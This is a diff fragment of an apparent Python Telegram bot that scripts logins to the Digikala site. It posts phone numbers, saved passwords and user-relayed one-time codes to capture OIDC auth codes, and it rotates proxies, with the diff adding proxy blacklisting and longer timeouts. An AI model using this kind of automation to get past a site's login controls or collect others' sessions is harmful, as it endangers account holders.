         session.headers.update({"Referer": res.url})
-        res = session.post(action_url, data=phone_payload, timeout=12)
+        res = session.post(action_url, data=phone_payload, timeout=(10, 18))
         logs.append(f"◀️ POST Phone Response | Status: {res.status_code}")
 
         soup = BeautifulSoup(res.text, "html.parser")
@@ -1235,7 +1478,7 @@ def process_phone_step(message):
                     pw_payload = extract_all_form_inputs(form_pw)
                     pw_payload[pw_input.get("name") or "password"] = saved_password
                     session.headers.update({"Referer": res.url})
-                    pw_res = session.post(pw_action, data=pw_payload, allow_redirects=False, timeout=12)
+                    pw_res = session.post(pw_action, data=pw_payload, allow_redirects=False, timeout=(10, 18))
                     logs.append(f"▶️ POST Password | Status: {pw_res.status_code}")
                     auth_code, curr_res = follow_oidc_redirects_for_code(session, pw_res, logs)
                     if auth_code:
@@ -1269,7 +1512,7 @@ def process_phone_step(message):
                     form_action = form_action.replace("&amp;", "&")
                     session.headers.update({"Referer": res.url})
                     payload = {"authenticationExecution": exec_val}
-                    res = session.post(form_action, data=payload, timeout=12)
+                    res = session.post(form_action, data=payload, timeout=(10, 18))
                     logs.append(f"◀️ OTP Switch Response | Status: {res.status_code}")
                     soup = BeautifulSoup(res.text, "html.parser")
             else:
@@ -1309,8 +1552,10 @@ def process_phone_step(message):
         bot.register_next_step_handler(msg_reply, process_code_step)
 
     except requests.exceptions.ProxyError:
-        send_final_file(chat_id, "❌ پروکسی شما کار نمی‌کند، لطفاً پروکسی جدید ثبت کنید.", logs, is_admin=is_admin)
+        mark_proxy_bad(proxy_url)
+        send_final_file(chat_id, "❌ پروکسی شما کار نمی‌کند و موقتاً کنار گذاشته شد، دوباره امتحان کنید.", logs, is_admin=is_admin)
     except requests.exceptions.Timeout:
+        mark_proxy_bad(proxy_url)
         send_final_file(chat_id, "❌ زمان اتصال به سرور دیجی‌کالا به پایان رسید (Timeout).", logs, is_admin=is_admin)
     except Exception as e:
         bot.send_message(chat_id, f"❌ خطای پیش‌بینی نشده در شروع عملیات: {str(e)}", reply_markup=get_main_keyboard(is_admin))
@@ -1344,7 +1589,7 @@ def process_code_step(message):
         otp_payload["code"] = code
 
         session.headers.update({"Referer": udata["otp_action_url"]})
-        res = session.post(udata["otp_action_url"], data=otp_payload, allow_redirects=False, timeout=12)
+        res = session.post(udata["otp_action_url"], data=otp_payload, allow_redirects=False, timeout=(10, 18))
         logs.append(f"▶️ POST OTP Code | Status: {res.status_code}")
 
         auth_code, _ = follow_oidc_redirects_for_code(session, res, logs)
